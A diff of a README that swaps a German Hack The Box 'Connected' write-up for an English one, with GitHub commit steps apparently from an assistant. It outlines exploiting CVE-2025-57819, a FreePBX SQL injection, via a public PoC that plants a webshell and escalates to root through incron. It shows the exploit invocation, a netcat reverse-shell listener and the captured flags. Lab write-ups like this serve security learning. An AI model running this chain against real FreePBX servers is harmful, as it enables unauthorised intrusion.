@@ -1,103 +1,82 @@
-## 🎯 Übersicht
-- **Maschine:** Connected
-- **Betriebssystem:** Sangoma Linux (CentOS 7 basiert)
-- **Schwierigkeitsgrad:** Easy/Medium
-- **Schwachstelle:** CVE-2025-57819 (Unauthenticated SQL Injection in FreePBX)
-- **Ergebnis:** Vollständiger Root-Zugriff (User & Root Flags erbeutet)
+# Hack The Box - Connected (Writeup)
 
-## 🔍 1. Reconnaissance (Aufklärung)
-Zuerst wurde die Ziel-IP (`10.129.232.175`) mit Nmap gescannt:
+## 🎯 Overview
+- **Machine:** Connected
+- **Operating System:** Sangoma Linux (CentOS 7 based)
+- **Difficulty:** Easy/Medium
+- **Vulnerability:** CVE-2025-57819 (Unauthenticated SQL Injection in FreePBX)
+- **Result:** Full Root Access (User & Root flags captured)
 
+## 🔍 1. Reconnaissance
+First, the target IP (`10.129.232.175`) was scanned using Nmap:
 ```bash
 nmap -sCV 10.129.232.175
 ```
-Ergebnis:
+Results:
 
-Port 22 (SSH): OpenSSH 7.4
+   Port 22 (SSH): OpenSSH 7.4
 
-Port 80/443 (HTTP/HTTPS): Apache httpd 2.4.6 (CentOS) mit PHP 7.4.16
+   Port 80/443 (HTTP/HTTPS): Apache httpd 2.4.6 (CentOS) with PHP 7.4.16
 
-Der Webserver leitete auf connected.htb weiter. Dies wurde in der /etc/hosts-Datei eingetragen.
+   The web server redirected to connected.htb. This was added to the /etc/hosts file.
 
+Analyzing the web application revealed that it was a FreePBX instance. The server was running a vulnerable version susceptible to a known SQL Injection.
+💥 2. Exploitation
 
-Die Analyse der Webanwendung zeigte, dass es sich um eine FreePBX-Instanz handelt.
+The machine was vulnerable to CVE-2025-57819, an unauthenticated SQL Injection in the checkPasswordReminder endpoint (/admin/ajax.php?module=userman&command=checkPasswordReminder).
 
+Instead of exploiting the SQL injection manually, a public Proof-of-Concept (PoC) was used to automate the full attack chain:
 
-💥 2. Ausnutzung der Schwachstelle (Exploitation)
+   SQL Injection: Inserts a malicious payload into the database.
 
-Die Maschine war anfällig für CVE-2025-57819, einer unauthentifizierten SQL-Injection im checkPasswordReminder-Endpunkt (/admin/ajax.php?module=userman&command=checkPasswordReminder).
+   Cronjob: Creates a scheduled task that drops a PHP webshell into the web directory.
 
-Anstatt die SQL-Injection manuell auszunutzen, wurde ein öffentlicher Proof-of-Concept (PoC) verwendet, der die gesamte Angriffskette automatisiert:
+   Webshell: Executes commands as the asterisk user.
 
-SQL-Injection: Erstellt einen neuen Admin-Benutzer oder injiziert einen Cronjob.
+   Privilege Escalation: Leverages incron (a file system monitoring service) to execute a script as root.
 
-Cronjob: Legt eine PHP-Webshell im Web-Verzeichnis ab.
+🛠️ Exploit Preparation
 
-Webshell: Führt Befehle als Benutzer asterisk aus.
-
-Privilegieneskalation: Nutzt incron (Dateiüberwachung), um ein Skript als root auszuführen.
-
-
-🛠️ Vorbereitung des Exploits
-
-Da das System keine systemweiten pip-Installationen erlaubte, wurde eine virtuelle Python-Umgebung erstellt:
-   
-    ```bash
-    python3 -m venv venv
-    source venv/bin/activate
-    pip install requests urllib3
-    ```
-
-🚀 Ausführung
-
-Das Exploit-Skript wurde mit der Ziel-URL, der eigenen IP (tun0) und dem Listener-Port ausgeführt:
-    
-    ```bash
-    python3 CVE-2025-57819.py connected.htb 10.10.16.96 4444
-
-Gleichzeitig lauschte ein Netcat-Listener auf Port 4444:
-
-    ```bash
-    nc -lvnp 4444
-
-
-Der Exploit führte die SQL-Injection erfolgreich durch, platzierte die Webshell und triggerte den Incron-Job. Innerhalb weniger Sekunden kam die Root-Shell auf dem Listener an.
-
-
+Since the system blocked system-wide pip installations (PEP 668), a Python virtual environment was created:
+```bash
+python3 -m venv venv
+source venv/bin/activate
+pip install requests urllib3
+```
+Simultaneously, a Netcat listener was started to catch the reverse shell:
+```bash
+nc -lvnp 4444
+```
+The exploit successfully performed the SQL Injection, placed the webshell, and triggered the incron job. Within seconds, a root shell connected back to the listener.
 🏁 3. Flags
 
-Nach dem Erhalt der Root-Shell wurden die Flags ausgelesen:
+After obtaining the root shell, the flags were retrieved:
 
-User Flag: 9edbce19b54df5e6b5cbc88765ccadaa
+   User Flag: 9edbce19b54df5e6b5cbc88765ccadaa
 
-Root Flag: 4e5a680e68c239b5198a1fa5826c0328
-
-
-🧹 4. Aufräumen
-
-Die während des Angriffs erstellte Webshell (shell.php) wurde manuell entfernt, um keine Spuren zu hinterlassen.
-📝 Fazit
-
-Die Maschine "Connected" demonstriert die Gefahr von ungepatchten Webanwendungen (FreePBX) und der Verkettung von Schwachstellen (SQLi -> RCE -> Root). Die Nutzung von incron für die Privilegieneskalation ist ein klassisches Szenario in Linux-Umgebungen, die Dateiüberwachungssysteme einsetzen.
-
-Tools: Nmap, Git, Python (venv), Netcat, Curl.
+   Root Flag: 4e5a680e68c239b5198a1fa5826c0328
 
 
-### 💾 Schritt 3: Speichern (Commit)
-Scrolle nach unten auf der Seite. 
-1. Unter "Commit changes" kannst du eine Nachricht eingeben, z.B. `Initial commit: Connected HTB Writeup`.
-2. Klicke auf den grünen Button **"Commit changes"**.
+🧹 4. Cleanup
 
-    ```bash
-    ### 🖼️ Schritt 4 (Optional): Screenshots hinzufügen
-    Deine anderen Repos (wie Unclaimed) haben oft Bilder. Wenn du deine Terminal-Screenshots (Exploit-Erfolg und Root-Shell) im       Repository haben willst:
-    1. Klicke im Repository auf **"Add file"** -> **"Upload files"**.
-    2. Lade deine Bilder hoch (z.B. `exploit.png` und `shell.png`).
-    3. Gehe zurück zur `README.md`, klicke auf Bearbeiten und füge ganz unten folgenden Code ein:
-    ```markdown
-    ## 📸 Screenshots
-    ![SQLi Confirmed](exploit.png)
-    ![Root Shell](shell.png)
+The webshell (shell.php) created during the attack was manually removed to clean up traces.
+📝 Conclusion
+
+The "Connected" machine demonstrates the danger of unpatched web applications (FreePBX) and the chaining of vulnerabilities (SQLi -> RCE -> Root). The use of incron for privilege escalation is a classic scenario in Linux environments that utilize file monitoring systems.
+
+Tools Used: Nmap, Git, Python (venv), Netcat (nc), Curl.
+
+
+
+***
+
+### 🚀 Next Steps for GitHub:
+1. Go to your new repository.
+2. Click the **pencil icon** to edit `README.md`.
+3. Paste the entire English text above into the editor.
+4. Scroll down, add a commit message like `Added full English writeup`, and click **Commit changes**.
+
+Your repository is now ready to be shared on LinkedIn!
 
 
 
@@ -108,4 +87,9 @@ Scrolle nach unten auf der Seite.
 
 
 
-    
+
+
+
+
+
+
